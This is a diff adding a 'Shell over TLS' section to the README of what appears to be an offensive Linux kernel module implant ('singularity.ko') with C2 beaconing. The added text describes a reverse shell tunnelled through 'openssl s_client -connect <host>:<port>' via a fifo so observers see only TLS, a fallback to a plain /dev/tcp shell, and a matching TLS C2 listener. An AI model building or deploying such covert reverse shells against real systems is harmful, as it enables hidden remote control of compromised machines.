@@ -237,6 +237,15 @@ runtime. They are sticky: only a JSON that carries the key updates the value,
 so `{}` keeps the last cadence (the loader module parameters
 `beacon_min`/`beacon_jitter` are only the initial values). Example:
 `{"host":"…","port":8081,"run":true,"min":30,"jitter":150}`.
+### Shell over TLS
+
+By default (`shell_tls=1`) the reverse shell runs over TLS using
+`openssl s_client -quiet -connect <host>:<port>` (shell stdin/stdout bridged
+through a fifo), so on-path relays and observers only see TLS. If the
+`openssl` binary is missing the generated command falls back to plain
+`/dev/tcp`. The receiver must then be a TLS listener
+(`c2_listener.py --tls cert.pem key.pem`). `insmod singularity.ko shell_tls=0`
+restores the plain `/dev/tcp` shell.
 
 ## Usage
 
